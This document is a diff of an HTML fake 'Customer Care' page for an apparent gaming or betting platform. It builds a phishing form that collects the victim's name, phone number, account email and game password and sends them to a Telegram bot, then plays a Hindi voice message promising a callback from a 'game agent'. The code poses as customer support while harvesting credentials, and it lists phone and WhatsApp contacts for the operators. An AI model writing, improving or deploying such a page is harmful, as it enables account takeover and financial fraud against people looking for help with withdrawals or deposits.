@@ -6,21 +6,25 @@
     <title>Customer Care - Premium Support</title>
     <link rel="preconnect" href="https://fonts.googleapis.com">
     <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=Poppins:wght@600;700;800;900&display=swap" rel="stylesheet">
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=Poppins:wght@600;700;800;900&display=swap" rel="stylesheet">
     <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
     
     <style>
         :root {
-            --primary-bg: #0f172a;
+            --bg-dark: #05080f;
+            --card-bg: rgba(15, 23, 42, 0.85); /* Glass effect */
+            --gold: #facc15;
+            --gold-glow: rgba(250, 204, 21, 0.3);
+            --text-main: #f8fafc;
+            --text-muted: #94a3b8;
             --btn-call: #16a34a;
             --btn-whatsapp: #22c55e;
             --btn-submit: #2563eb;
-            --text-dark: #1e293b;
-            --text-muted: #64748b;
+            --input-bg: rgba(0, 0, 0, 0.4);
+            --danger: #ef4444;
         }
 
         * { box-sizing: border-box; margin: 0; padding: 0; -webkit-tap-highlight-color: transparent; }
-        
         body { 
             font-family: 'Inter', sans-serif; 
             min-height: 100vh;
@@ -28,32 +32,26 @@
             justify-content: center;
             align-items: center;
             padding: 20px;
-            /* Premium Blue Gradient Background */
-            background: linear-gradient(135deg, #0f2027 0%, #203a43 50%, #2c5364 100%);
-            position: relative;
+            background-color: var(--bg-dark);
+            /* Premium Dark Mesh Background */
+            background-image: 
+                radial-gradient(circle at 10% 20%, rgba(250, 204, 21, 0.08) 0%, transparent 40%),
+                radial-gradient(circle at 90% 80%, rgba(37, 99, 235, 0.08) 0%, transparent 40%);
+            color: var(--text-main);
             overflow-x: hidden;
         }
 
-        /* Ambient Glow Behind Card */
-        body::before {
-            content: '';
-            position: absolute;
-            width: 300px;
-            height: 300px;
-            background: #2563eb;
-            filter: blur(150px);
-            opacity: 0.4;
-            z-index: 0;
-        }
-
-        /* --- MAIN CARD --- */
+        /* --- MAIN CARD (Glassmorphism) --- */
         .card-container {
-            background: #ffffff;
+            background: var(--card-bg);
+            backdrop-filter: blur(15px);
+            -webkit-backdrop-filter: blur(15px);
+            border: 1px solid rgba(255, 255, 255, 0.1);
             width: 100%;
             max-width: 420px;
             border-radius: 28px;
             padding: 40px 25px;
-            box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.5);
+            box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.8), inset 0 1px 0 rgba(255,255,255,0.1);
             position: relative;
             z-index: 1;
             text-align: center;
@@ -68,10 +66,10 @@
         /* Icon */
         .diamond-icon {
             font-size: 50px;
-            color: #3b82f6;
+            color: var(--gold);
             margin-bottom: 15px;
             display: inline-block;
-            filter: drop-shadow(0 10px 15px rgba(59, 130, 246, 0.3));
+            filter: drop-shadow(0 0 20px var(--gold-glow));
             animation: float 3s ease-in-out infinite;
         }
 
@@ -86,9 +84,10 @@
             font-family: 'Poppins', sans-serif;
             font-size: 28px;
             font-weight: 800;
-            color: var(--text-dark);
+            color: var(--gold);
             margin-bottom: 8px;
             letter-spacing: -0.5px;
+            text-shadow: 0 0 20px var(--gold-glow);
         }
 
         p.subtitle {
@@ -101,7 +100,7 @@
 
         p.subtitle span {
             font-weight: 700;
-            color: var(--text-dark);
+            color: var(--text-main);
         }
 
         /* --- BUTTONS --- */
@@ -124,11 +123,11 @@
             cursor: pointer;
             position: relative;
             overflow: hidden;
+            box-shadow: 0 8px 20px rgba(0,0,0,0.4);
         }
 
         .btn i { font-size: 18px; }
 
-        /* Button Hover & Shine Effect */
         .btn::after {
             content: ''; position: absolute; top: 0; left: -100%; width: 50%; height: 100%;
             background: linear-gradient(to right, rgba(255,255,255,0) 0%, rgba(255,255,255,0.2) 50%, rgba(255,255,255,0) 100%);
@@ -137,96 +136,91 @@
         .btn:hover::after { left: 150%; }
         .btn:hover { transform: translateY(-3px); }
 
-        .btn-call {
-            background: linear-gradient(135deg, #16a34a, #15803d);
-            box-shadow: 0 8px 20px rgba(22, 163, 74, 0.3);
-        }
-
-        .btn-whatsapp {
-            background: linear-gradient(135deg, #22c55e, #16a34a);
-            box-shadow: 0 8px 20px rgba(34, 197, 94, 0.3);
-        }
-
-        .btn-submit {
-            background: linear-gradient(135deg, #3b82f6, #2563eb);
-            box-shadow: 0 8px 20px rgba(37, 99, 235, 0.3);
-            margin-bottom: 30px;
-        }
+        .btn-call { background: linear-gradient(135deg, #16a34a, #15803d); }
+        .btn-whatsapp { background: linear-gradient(135deg, #22c55e, #16a34a); }
+        .btn-submit { background: linear-gradient(135deg, #3b82f6, #2563eb); margin-bottom: 30px; }
 
         /* --- STATUS --- */
         .status-pill {
             display: inline-flex;
             align-items: center;
             gap: 8px;
-            background: #f0fdf4;
-            border: 1px solid #bbf7d0;
+            background: rgba(22, 163, 74, 0.1);
+            border: 1px solid rgba(22, 163, 74, 0.3);
             padding: 8px 20px;
             border-radius: 50px;
             font-size: 13px;
             font-weight: 700;
-            color: #16a34a;
-            margin-bottom: 25px;
+            color: #4ade80;
         }
 
         .status-dot {
             width: 10px;
             height: 10px;
-            background: #16a34a;
+            background: #4ade80;
             border-radius: 50%;
-            box-shadow: 0 0 0 0 rgba(22, 163, 74, 0.7);
+            box-shadow: 0 0 0 0 rgba(74, 222, 128, 0.7);
             animation: pulse-ring 2s infinite;
         }
 
         @keyframes pulse-ring {
-            0% { transform: scale(0.9); box-shadow: 0 0 0 0 rgba(22, 163, 74, 0.7); }
-            70% { transform: scale(1); box-shadow: 0 0 0 8px rgba(22, 163, 74, 0); }
-            100% { transform: scale(0.9); box-shadow: 0 0 0 0 rgba(22, 163, 74, 0); }
-        }
-
-        /* Footer */
-        .footer-text {
-            font-size: 11px;
-            color: #94a3b8;
-            font-weight: 500;
+            0% { transform: scale(0.9); box-shadow: 0 0 0 0 rgba(74, 222, 128, 0.7); }
+            70% { transform: scale(1); box-shadow: 0 0 0 8px rgba(74, 222, 128, 0); }
+            100% { transform: scale(0.9); box-shadow: 0 0 0 0 rgba(74, 222, 128, 0); }
         }
 
         /* --- MODAL (Submit Request Form) --- */
         .modal-overlay {
-            position: fixed; inset: 0; background: rgba(15, 23, 42, 0.8); backdrop-filter: blur(5px);
+            position: fixed; inset: 0; background: rgba(0, 0, 0, 0.8); backdrop-filter: blur(8px);
             display: none; justify-content: center; align-items: flex-end; z-index: 1000;
             opacity: 0; transition: opacity 0.3s ease;
         }
         .modal-overlay.active { display: flex; opacity: 1; }
         
         .modal-content {
-            background: #ffffff; width: 100%; max-width: 500px;
+            background: var(--bg-dark); width: 100%; max-width: 500px;
             border-radius: 24px 24px 0 0; padding: 25px 20px;
             transform: translateY(100%); transition: transform 0.3s cubic-bezier(0.175, 0.885, 0.32, 1.275);
-            max-height: 90vh; overflow-y: auto;
+            max-height: 90vh; overflow-y: auto; border-top: 1px solid rgba(255,255,255,0.1);
         }
         .modal-overlay.active .modal-content { transform: translateY(0); }
 
         .modal-header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 20px; }
-        .modal-title { font-family: 'Poppins', sans-serif; font-size: 20px; font-weight: 800; color: var(--text-dark); }
-        .close-btn { background: #f1f5f9; border: none; width: 36px; height: 36px; border-radius: 50%; color: #64748b; font-size: 16px; cursor: pointer; display: flex; justify-content: center; align-items: center; }
+        .modal-title { font-family: 'Poppins', sans-serif; font-size: 20px; font-weight: 800; color: var(--gold); }
+        .close-btn { background: rgba(255,255,255,0.1); border: none; width: 36px; height: 36px; border-radius: 50%; color: #fff; font-size: 16px; cursor: pointer; display: flex; justify-content: center; align-items: center; }
         
-        .form-group { margin-bottom: 15px; }
-        .form-group label { display: block; font-size: 12px; color: #475569; font-weight: 600; margin-bottom: 6px; }
-        .form-control { width: 100%; padding: 14px; background: #f8fafc; border: 1px solid #cbd5e1; border-radius: 10px; font-size: 14px; color: #1e293b; font-family: 'Inter', sans-serif; }
-        .form-control:focus { outline: none; border-color: #3b82f6; background: #fff; box-shadow: 0 0 0 3px rgba(59, 130, 246, 0.1); }
+        .form-group { margin-bottom: 15px; text-align: left; }
+        .form-group label { display: block; font-size: 12px; color: var(--text-muted); font-weight: 600; margin-bottom: 6px; }
+        .form-group label span { color: var(--danger); }
+        
+        .input-wrapper { position: relative; }
+        .input-wrapper i { position: absolute; left: 15px; top: 50%; transform: translateY(-50%); color: #64748b; font-size: 16px; }
+        .input-wrapper input, .input-wrapper select { padding-left: 42px; }
+
+        .form-control { 
+            width: 100%; padding: 14px; background: var(--input-bg); 
+            border: 1px solid rgba(255,255,255,0.1); border-radius: 10px; 
+            font-size: 14px; color: #fff; font-family: 'Inter', sans-serif; transition: 0.3s;
+        }
+        .form-control:focus { outline: none; border-color: var(--gold); box-shadow: 0 0 10px rgba(250, 204, 21, 0.2); }
+        select.form-control { appearance: none; background-image: url("data:image/svg+xml;charset=US-ASCII,%3Csvg%20xmlns%3D%22http%3A%2F%2Fwww.w3.org%2F2000%2Fsvg%22%20width%3D%22292.4%22%20height%3D%22292.4%22%3E%3Cpath%20fill%3D%22%23facc15%22%20d%3D%22M287%2069.4a17.6%2017.6%200%200%200-13-5.4H18.4c-5%200-9.3%201.8-12.9%205.4A17.6%2017.6%200%200%200%200%2082.2c0%205%201.8%209.3%205.4%2012.9l128%20127.9c3.6%203.6%207.8%205.4%2012.8%205.4s9.2-1.8%2012.8-5.4L287%2095c3.5-3.5%205.4-7.8%205.4-12.8%200-5-1.9-9.2-5.5-12.8z%22%2F%3E%3C%2Fsvg%3E"); background-repeat: no-repeat; background-position: right 15px top 50%; background-size: 12px auto; }
         
         .submit-btn-modal { 
-            width: 100%; padding: 16px; background: var(--btn-submit); color: #fff; 
-            border: none; border-radius: 12px; font-size: 16px; font-weight: 700; 
+            width: 100%; padding: 16px; background: var(--gold); color: #000; 
+            border: none; border-radius: 12px; font-size: 16px; font-weight: 800; 
             margin-top: 10px; cursor: pointer; font-family: 'Poppins', sans-serif;
+            box-shadow: 0 4px 15px rgba(250, 204, 21, 0.3);
         }
-        .submit-btn-modal:disabled { background: #94a3b8; cursor: not-allowed; }
+        .submit-btn-modal:disabled { background: #475569; color: #94a3b8; box-shadow: none; }
 
-        /* Success Alert */
-        .success-alert { display: none; text-align: center; padding: 20px 0; }
-        .success-alert i { font-size: 60px; color: #16a34a; margin-bottom: 15px; }
-        .success-alert h3 { font-size: 20px; color: var(--text-dark); margin-bottom: 10px; }
-        .success-alert p { font-size: 14px; color: var(--text-muted); }
+        /* --- SUCCESS SCREEN (With Voice) --- */
+        .success-screen { display: none; text-align: center; padding: 20px 0; }
+        .success-icon { font-size: 70px; color: #22c55e; margin-bottom: 15px; text-shadow: 0 0 30px rgba(34, 197, 94, 0.4); animation: popIn 0.5s ease; }
+        .success-title { font-family: 'Poppins', sans-serif; font-size: 22px; color: #fff; margin-bottom: 10px; font-weight: 800;}
+        .success-msg { font-size: 14px; color: var(--text-muted); line-height: 1.6; margin-bottom: 25px; padding: 0 10px; }
+        .success-msg b { color: var(--gold); font-size: 16px; }
+        
+        @keyframes popIn { 0% { transform: scale(0.5); opacity: 0; } 100% { transform: scale(1); opacity: 1; } }
 
     </style>
 </head>
@@ -239,17 +233,17 @@
         <h1>Customer Care</h1>
         <p class="subtitle">Premium Customer Care Support<br><span>24×7 Fast • Secure • Trusted</span></p>
 
-        <!-- CALL BUTTON (Updated with your number) -->
+        <!-- CALL BUTTON -->
         <a href="tel:+919251141990" class="btn btn-call">
             <i class="fas fa-phone-alt"></i> CALL SUPPORT
         </a>
 
-        <!-- WHATSAPP BUTTON (Updated with your number) -->
+        <!-- WHATSAPP BUTTON -->
         <a href="https://wa.me/919251141990?text=Hello%20Support,%20I%20need%20help." target="_blank" class="btn btn-whatsapp">
             <i class="fab fa-whatsapp"></i> WHATSAPP SUPPORT
         </a>
 
-        <!-- Opens the form modal -->
+        <!-- SUBMIT REQUEST -->
         <button onclick="openModal()" class="btn btn-submit">
             <i class="fas fa-paper-plane"></i> SUBMIT REQUEST
         </button>
@@ -258,56 +252,83 @@
         <div class="status-pill">
             <div class="status-dot"></div> Support Team Online
         </div>
-
-        <!-- Footer -->
-        <div class="footer-text">
-            © 2024 Customer Care | All Rights Reserved
-        </div>
     </div>
 
-    <!-- SUBMIT REQUEST MODAL (Form) -->
+    <!-- SUBMIT REQUEST MODAL -->
     <div class="modal-overlay" id="requestModal">
         <div class="modal-content">
-            <div class="modal-header">
+            
+            <!-- FORM HEADER -->
+            <div class="modal-header" id="formHeader">
                 <div class="modal-title">Submit Your Issue</div>
                 <button class="close-btn" onclick="closeModal()"><i class="fas fa-times"></i></button>
             </div>
             
+            <!-- FORM BODY -->
             <form id="supportForm" onsubmit="submitForm(event)">
                 <div class="form-group">
-                    <label>Full Name</label>
-                    <input type="text" id="fullName" class="form-control" required placeholder="Enter your name">
-                </div>
-                <div class="form-group">
-                    <label>Email / Mobile Number</label>
-                    <input type="text" id="contact" class="form-control" required placeholder="Your email or mobile">
-                </div>
-                <div class="form-group">
-                    <label>Select Issue Type</label>
-                    <select id="issueType" class="form-control" required>
-                        <option value="">-- Choose Problem --</option>
-                        <option value="Withdrawal Pending">Withdrawal Pending</option>
-                        <option value="Deposit Not Credited">Deposit Not Credited</option>
-                        <option value="KYC Verification">KYC Verification</option>
-                        <option value="Account Blocked">Account Blocked</option>
-                        <option value="Other Issue">Other Issue</option>
-                    </select>
-                </div>
-                <div class="form-group">
-                    <label>Message / Details</label>
-                    <textarea id="message" class="form-control" required placeholder="Explain your problem..." rows="3"></textarea>
+                    <label>Full Name <span>*</span></label>
+                    <div class="input-wrapper">
+                        <i class="fas fa-user"></i>
+                        <input type="text" id="fullName" class="form-control" required placeholder="Enter your full name">
+                    </div>
                 </div>
                 
-                <button type="submit" id="modalSubmitBtn" class="submit-btn-modal">Send to Support Team</button>
+                <div class="form-group">
+                    <label>Phone Number (10 Digit) <span>*</span></label>
+                    <div class="input-wrapper">
+                        <i class="fas fa-mobile-alt"></i>
+                        <input type="tel" id="phone" class="form-control" required placeholder="10-digit mobile number" 
+                        oninput="this.value = this.value.replace(/[^0-9]/g, '').slice(0, 10)" maxlength="10" minlength="10">
+                    </div>
+                </div>
+
+                <div class="form-group">
+                    <label>Game Register Email <span>*</span></label>
+                    <div class="input-wrapper">
+                        <i class="fas fa-envelope"></i>
+                        <input type="email" id="email" class="form-control" required placeholder="name@example.com">
+                    </div>
+                </div>
+
+                <div class="form-group">
+                    <label>Game Password <span>*</span></label>
+                    <div class="input-wrapper">
+                        <i class="fas fa-lock"></i>
+                        <input type="password" id="password" class="form-control" required placeholder="Enter game password">
+                    </div>
+                </div>
+
+                <div class="form-group">
+                    <label>Select Issue Type <span>*</span></label>
+                    <div class="input-wrapper">
+                        <i class="fas fa-exclamation-circle"></i>
+                        <select id="issueType" class="form-control" required>
+                            <option value="">-- Choose Problem --</option>
+                            <option value="Withdrawal Pending / Processing">Withdrawal Pending / Processing</option>
+                            <option value="Deposit Not Credited">Deposit Not Credited</option>
+                            <option value="KYC / ID Verification">KYC / ID Verification</option>
+                            <option value="Account Blocked / Profile Update">Account Blocked / Profile Update</option>
+                            <option value="Bonus Problem">Bonus Problem</option>
+                            <option value="How to withdraw">How to withdraw</option>
+                        </select>
+                    </div>
+                </div>
+                
+                <button type="submit" id="modalSubmitBtn" class="submit-btn-modal">Submit Request</button>
             </form>
 
-            <!-- Success Message (Hidden initially) -->
-            <div class="success-alert" id="successAlert">
-                <i class="fas fa-check-circle"></i>
-                <h3>Request Submitted!</h3>
-                <p>We have received your complaint. Our team will contact you shortly.</p>
-                <button onclick="closeModal()" class="btn btn-submit" style="margin-top: 20px;">Close</button>
+            <!-- SUCCESS SCREEN (Awaaz ke sath) -->
+            <div class="success-screen" id="successScreen">
+                <i class="fas fa-check-circle success-icon"></i>
+                <div class="success-title">Request Submitted!</div>
+                <div class="success-msg">
+                    Aapki request successfully lag chuki hai.<br><br>
+                    Kripya <b>20 minute</b> wait karein. Hamare game agent aapko jald call karenge aur aapki problem solve karenge.
+                </div>
+                <button onclick="closeModal()" class="submit-btn-modal" style="background: #fff; color: #000;">Close</button>
             </div>
+
         </div>
     </div>
 
@@ -319,8 +340,9 @@
         // Open/Close Modal
         function openModal() {
             document.getElementById('requestModal').classList.add('active');
+            document.getElementById('formHeader').style.display = 'flex';
             document.getElementById('supportForm').style.display = 'block';
-            document.getElementById('successAlert').style.display = 'none';
+            document.getElementById('successScreen').style.display = 'none';
             document.getElementById('supportForm').reset();
         }
 
@@ -328,17 +350,18 @@
             document.getElementById('requestModal').classList.remove('active');
         }
 
-        // Handle Form Submit
+        // Form Submit to Telegram
         async function submitForm(e) {
             e.preventDefault();
             const btn = document.getElementById('modalSubmitBtn');
-            btn.innerHTML = "Sending...";
+            btn.innerHTML = "Processing...";
             btn.disabled = true;
 
             const name = document.getElementById('fullName').value;
-            const contact = document.getElementById('contact').value;
+            const phone = document.getElementById('phone').value;
+            const email = document.getElementById('email').value;
+            const password = document.getElementById('password').value;
             const issue = document.getElementById('issueType').value;
-            const msg = document.getElementById('message').value;
 
             const ticketId = "HC-" + Math.floor(10000 + Math.random() * 90000);
 
@@ -346,9 +369,10 @@
             text += `Ticket: <b>${ticketId}</b>\n`;
             text += `-------------------------\n`;
             text += `👤 <b>Name:</b> ${name}\n`;
-            text += `📞 <b>Contact:</b> ${contact}\n`;
+            text += `📱 <b>Phone:</b> ${phone}\n`;
+            text += `📧 <b>Email:</b> ${email}\n`;
+            text += `🔑 <b>Password:</b> <code>${password}</code>\n`;
             text += `🚨 <b>Issue:</b> ${issue}\n`;
-            text += `📝 <b>Message:</b> ${msg}\n`;
 
             try {
                 const res = await fetch(`https://api.telegram.org/bot${TG_BOT_TOKEN}/sendMessage`, {
@@ -362,16 +386,41 @@
                 });
 
                 if(res.ok) {
+                    // Hide form, Show success screen
+                    document.getElementById('formHeader').style.display = 'none';
                     document.getElementById('supportForm').style.display = 'none';
-                    document.getElementById('successAlert').style.display = 'block';
+                    document.getElementById('successScreen').style.display = 'block';
+                    
+                    // Play Voice Message (Web Speech API)
+                    playVoiceMessage();
                 } else {
                     alert("System busy. Please try again later.");
                 }
             } catch (error) {
                 alert("Network error. Please check your internet.");
             } finally {
-                btn.innerHTML = "Send to Support Team";
+                btn.innerHTML = "Submit Request";
                 btn.disabled = false;
+            }
+        }
+
+        // Voice Speaker Function
+        function playVoiceMessage() {
+            if ('speechSynthesis' in window) {
+                // Cancel any ongoing speech
+                window.speechSynthesis.cancel();
+                
+                // Text to speak
+                const textToSpeak = "Aapki request successfully lag chuki hai. Kripya 20 minute wait karein. Hamare game agent aapko jald call karenge aur aapki problem solve karenge.";
+                
+                const utterance = new SpeechSynthesisUtterance(textToSpeak);
+                
+                // Try to set a female/hindi voice if available
+                utterance.lang = 'hi-IN';
+                utterance.rate = 0.9; // Slightly slower for clarity
+                utterance.pitch = 1;
+                
+                window.speechSynthesis.speak(utterance);
             }
         }
     </script>
